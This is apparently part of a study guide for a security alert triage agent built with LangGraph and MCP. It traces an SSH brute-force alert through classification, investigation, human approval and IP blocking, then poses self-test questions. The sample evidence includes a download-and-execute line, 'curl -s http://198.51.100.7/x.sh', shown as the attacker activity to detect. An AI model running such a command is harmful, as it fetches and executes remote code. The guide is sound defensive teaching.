+- Scores depend on the embedding model; changing the model invalidates both the index file and the threshold.
+- Bump `ATTACK_VERSION` deliberately: it changes the corpus and the index file name.
+- `05-multi-agent/data/` and `.fastembed_cache/` are gitignored, so the first run downloads about 50 MB of STIX data and the model.
+> NOTE: `05-multi-agent/agent.py` is not committed yet.
+
+## 4. One request, end to end
+
+_Trace a single request through the triage graph: each node, the state before and after, MCP tool calls, what the checkpointer saves, and what shows up in LangSmith._
+
+**The request:** the first sample alert in `04-langgraph/triage.py:38`, run with `uv run python 04-langgraph/triage.py`:
+> "SIEM alert 2026-11-24 03:06Z: multiple failed SSH logins for user postgres on db01, followed by a successful login from the same source. Please investigate."
+
+> NOTE: The LLM outputs below (classification, severity, chosen IPs, reasons) are what the runbook and data *should* produce, not a captured run. To see the real values for your run, use `history.py <thread_id>` or the LangSmith trace.
+
+| # | Node | What it does | State after (changed keys only) | Checkpoint |
+| --- | --- | --- | --- | --- |
+| 0 | *(input)* | `graph.astream({"alert": ...}, config)`, with `thread_id = "<run_id>-0"` | `alert` | source `input` |
+| 1 | `classify` | One structured-output LLM call (`AlertType`) | `alert_type: "ssh"` | saved |
+| 2 | `ssh_investigate` | 2 + N MCP calls over the one stdio session: `lookup_failed_attempts_by_ip` → `IP 203.0.113.45 had 4…`, `IP 198.51.100.7 had 2…`; `grep_log("Accepted\|sudo")` → the 3 accepted/sudo lines including `curl -s http://198.51.100.7/x.sh`; `lookup_ip` for each IP. Streams `custom` progress messages. | `findings` += 3 entries (failed counts, logins/sudo, reputation) | saved |
+| 3 | `assess` | Reads `runbook.md` and puts runbook + alert + findings into one prompt; structured output `Assessment` | `severity: "HIGH"` (download-and-execute after login), `ips_to_block: ["198.51.100.7", …]`, `block_reasons`, `reason` | saved |
+| 4 | `check_ips` | Plain code: valid IP? seen in findings? not internal? IPv4? Then dedupe | `ips_to_block` (filtered), `rejected_ips` | saved |
+| — | `pick_next` | `HIGH` and the list is non-empty → `"approve"` | — | — |
+| 5 | `approve` | `interrupt({...})` → the stream yields `__interrupt__`, and the run **stops** | unchanged | saved with `next=("approve",)` and a pending interrupt. The process could exit here; the run waits in Postgres. |
+| 6 | `approve` (resumed) | `main` asks `approve / reject?` and sends `Command(resume="approve")` with the same config. The node **runs again from the top**; `interrupt()` now returns `"approve"` | `actions` += `"Approved to block IPs: …"`, then `goto="act"` | saved |
+| 7 | `act` | `block_ip(ip, reason)` for each IP, appending to `03-MCP/data/blocklist.txt` (skips IPs already listed) | `actions` += `"IP … blocked for reason: …"` | saved |
+| 8 | `report` | Fills in the Markdown template from state: findings, assessment, proposed blocks, dropped IPs, actions | `report` | saved, `next=()` |
+| — | *(after)* | `graph.aget_state(config).values["report"]` is printed | — | — |
+
+```mermaid
+sequenceDiagram
+    participant User
+    participant Main as triage.py main
+    participant Graph
+    participant LLM as Claude
+    participant MCP as ops-mcp
+    participant PG as Postgres
+    User->>Main: run script
+    Main->>MCP: open stdio session, load_mcp_tools
+    Main->>Graph: astream({"alert"}, thread_id)
+    Graph->>PG: checkpoint (input)
+    Graph->>LLM: classify (AlertType)
+    LLM-->>Graph: ssh
+    Graph->>PG: checkpoint
+    Graph->>MCP: lookup_failed_attempts_by_ip
+    Graph->>MCP: grep_log "Accepted|sudo"
+    Graph->>MCP: lookup_ip × N
+    MCP-->>Graph: counts, lines, reputations → findings
+    Graph->>PG: checkpoint
+    Graph->>LLM: assess (runbook + findings → Assessment)
+    LLM-->>Graph: HIGH, ips_to_block, reasons
+    Graph->>PG: checkpoint
+    Graph->>Graph: check_ips (code filter)
+    Graph->>PG: checkpoint
+    Graph->>PG: approve → interrupt saved
+    Graph-->>Main: __interrupt__ payload
+    Main->>User: "approve / reject?"
+    User-->>Main: approve
+    Main->>Graph: astream(Command(resume="approve"), same thread_id)
+    Graph->>PG: load latest checkpoint
+    Graph->>Graph: approve re-runs → goto act
+    Graph->>Graph: act → block_ip → blocklist.txt
+    Graph->>Graph: report
+    Graph->>PG: checkpoints (approve, act, report)
+    Main->>Graph: aget_state(thread_id)
+    Graph-->>Main: report
+    Main->>User: print report
+```
+
+**What shows up in LangSmith.** Two root traces for this thread, one for the first `astream` call (ending at the interrupt) and one for the resume. Group them by the `thread_id` in their metadata. Inside each trace:
+- one run per node;
+- the `classify` and `assess` model calls, with their JSON-schema structured output;
+- the MCP tool calls as tool runs under `ssh_investigate`.
+
+A **web** alert instead shows the nested agent's `model` → `tools` → `model` loop as a sub-tree under `web_investigate`. A **benign** alert skips investigation, and `assess` should return LOW with no IPs, so the run goes straight to `report` without an interrupt.
+
+**Variations to try:**
+- Answer `reject`. `approve` takes `goto="report"`, `act` never runs, and the report shows the proposed IPs as rejected.
+- Fork at `assess` with `{"severity": "MEDIUM"}`. `pick_next` routes to `report`, which says "Not actioned: severity MEDIUM…".
+
+## 5. Change log for study
+
+_Newest first._
+
+| Date | What changed | Concept shown | Files | Commit |
+| --- | --- | --- | --- | --- |
+| | | | | |
+
+## 6. Test yourself
+
+_Questions to answer without looking at the code; answers in a collapsed `<details>` block under each._
+
+**Raw loop (01)**
+
+1. In the raw loop, how does the code know the model wants another round, and where do tool results go in the message list?
+<details><summary>Answer</summary>
+
+`resp.stop_reason == "tool_use"`. Results are sent back as a **user** message holding `tool_result` blocks, each matched to its call by `tool_use_id` (`01-raw-loop/agent.py:217-237`).
+</details>
+
+2. Why does `_safe()` call `.resolve()` before checking that the path is inside `data/`?
+<details><summary>Answer</summary>
+
+A plain string or prefix check misses `../`, symlinks and paths like `data2/`. Resolving gives the real absolute path; then `DATA in path.parents` is a reliable containment test.
+</details>
+
+3. Two lines of `01-raw-loop/agent.py` make the forced `submit_report` on the last step ineffective, and also double the cost. Which two, and why?
+<details><summary>Answer</summary>
+
+`client.messages.create` is called twice per step (`:206-212`). The second call has no `tool_choice`, so it overwrites `resp` and ignores the forced tool, and every step pays for two model calls.
+</details>
+
+**create_agent and middleware (02)**
+
+4. Why does `HumanInTheLoopMiddleware` need a checkpointer, and what must stay the same between the first `invoke` and the resume?
+<details><summary>Answer</summary>
+
+The interrupt ends the call; the paused state lives only in the checkpointer. The resume (`Command(resume={"decisions": [...]})`) must use the same `thread_id` so the agent loads that state. You also need one decision per pending action request.
+</details>
+
+5. What do `trigger` and `keep` mean in `SummarizationMiddleware`, and what's the risk of a 2,000-token trigger?
+<details><summary>Answer</summary>
+
+`trigger`: when to summarize (at 10 messages or 2,000 tokens). `keep`: how many recent messages stay verbatim (4). With a trigger that low, tool output such as log lines gets summarized almost at once, and the model loses the exact evidence it's told to cite.
+</details>
+
+**MCP (03)**
+
+6. ops-mcp exposes the runbook as a *resource* and `grep_log` as a *tool*. What's the practical difference for an agent built with `create_agent`?
+<details><summary>Answer</summary>
+
+Tools are offered to the model, which decides to call them. Resources are data for the *client application* to read. `load_mcp_tools` turns only the tools into LangChain tools, so the agent never sees the runbook unless your code fetches it and puts it in the prompt (or a tool reads the file).
+</details>
+
+7. Why does `triage.py` use `client.session("ops")` + `load_mcp_tools(session)` rather than `client.get_tools()`?
+<details><summary>Answer</summary>
+
+Tools from `get_tools()` start a new stdio server process for every call. One session keeps one server process for the whole run. The session must stay open while the graph runs, which is why `main`'s loop sits inside the `async with`.
+</details>
+
+8. Why does `block_ip` stay a local tool rather than moving into ops-mcp?
+<details><summary>Answer</summary>
+
+It's the one tool with a side effect, and its approval gate (HITL middleware, or the graph's `approve` node) lives in the agent. Keeping it local keeps the approval next to the action. Read-only tools are safe to share through MCP.
+</details>
+
+**LangGraph triage (04)**
+
+9. `findings` and `actions` have `operator.add` reducers, while `ips_to_block` has none. What would break if `ips_to_block` had a reducer too?
+<details><summary>Answer</summary>
+
+`check_ips` *replaces* the assessor's list with the filtered one. With an add reducer, its return value would be appended to the unfiltered list, so rejected IPs would stay and could be blocked.
+</details>
+
+10. `approve` has no outgoing `add_edge`. How does LangGraph know where it can go, and how does Studio draw it?
+<details><summary>Answer</summary>
+
+It returns `Command(goto=..., update=...)`. The return annotation `Command[Literal["act", "report"]]` declares the possible destinations, and the graph drawing uses it to show both edges.
+</details>
+
+11. After `Command(resume="approve")`, which code in `approve` runs, and why does that make `block_ip` idempotent rather than calling it inside `approve`?
+<details><summary>Answer</summary>
+
+The whole node runs again from its first line; `interrupt()` returns the resume value instead of pausing. Nodes can also re-run on forks, replays and retries, so side effects go in their own node (`act`) and are made safe to repeat (`block_ip` skips IPs already listed).
+</details>
+
+12. Name the four checks `check_ips` applies. Why is "seen in findings" the most important one for an LLM pipeline?
+<details><summary>Answer</summary>
+
+Valid IP address; present in the findings text; not in 10/8, 172.16/12 or 192.168/16; IPv4. "Seen in findings" catches **hallucinated or misremembered IPs**: the assessor can only block addresses the evidence actually contains.
+</details>
+
+13. Why does `studio_graph` pass `checkpointer=None`, and why is it an async context manager rather than a plain function?
+<details><summary>Answer</summary>
+
+`langgraph dev` provides its own persistence and refuses a graph compiled with a checkpointer. The context manager keeps the MCP stdio session open for as long as the server uses the graph, and closes it afterwards.
+</details>
+
+14. In `stream_run`, what tells an outer-graph update apart from an update from the web agent, and why are root-level `messages` tokens skipped?
+<details><summary>Answer</summary>
+
+`subgraphs=True` makes every item `(ns, mode, chunk)`. `ns == ()` is the outer graph; a non-empty `ns` like `("web_investigate:<id>",)` is the nested agent. Root-level LLM tokens are skipped because they're the structured-output JSON from `classify`/`assess`, not prose worth printing.
+</details>
+
+**History and forks (04)**
+
+15. In `fork.py`, what does `as_node="assess"` change, and do reducers apply to `aupdate_state`?
+<details><summary>Answer</summary>
+
+The update counts as if `assess` had produced it, so execution continues with `assess`'s successor (`check_ips`). Yes, reducers apply: updating `findings` appends to it.
+</details>
+
+16. Why does `fork.py` take the *oldest* checkpoint matching a step number?
+<details><summary>Answer</summary>
+
+Forks add checkpoints to the same thread, so after one fork the same `step` number exists on several branches. `aget_state_history` is newest first, so `matches[-1]` is the original run's checkpoint.
+</details>
+
+**Agentic RAG (05)**
+
+17. Why does `FastEmbed.embed_query` call `query_embed` instead of `embed`?
+<details><summary>Answer</summary>
+
+BGE models are trained with an instruction prefix on **queries** but not on documents. Embedding the query the same way as the documents lowers retrieval quality.
+</details>
+
+18. What two problems does `MIN_SCORE` solve, and why does the "no match" message tell the model to rephrase?
+<details><summary>Answer</summary>
+
+Without it, similarity search always returns the top k, even irrelevant ones, and the model treats them as evidence. The threshold turns weak hits into an explicit miss. The rephrase hint uses the agentic loop: the agent can retry with ATT&CK vocabulary (raw log lines score low by design).
+</details>
+
+19. Why is retrieval here a tool the agent calls (agentic RAG) rather than a step that always runs before the model?
+<details><summary>Answer</summary>
+
+A useful query depends on what the investigation found ("brute force against SSH accounts"), which isn't known until the log/IP tools have run. The agent can also search once per behaviour, and rephrase on a miss.
+</details>
+
+20. What does `grounding()` flag, and what does an "unsourced link" tell you?
+<details><summary>Answer</summary>
+
+Technique IDs and ATT&CK URLs in the final report that never appeared in any `search_mitre_attack` result. An unsourced link means the model cited a technique from its own memory but formatted it as though it came from the lookup.
+</details>
+
+## 7. Ideas for the product version
+
+_What a fuller, product-grade version should do differently: memory design (separate rules / state / log; enforced compaction), evaluation, deployment, Terraform, security._
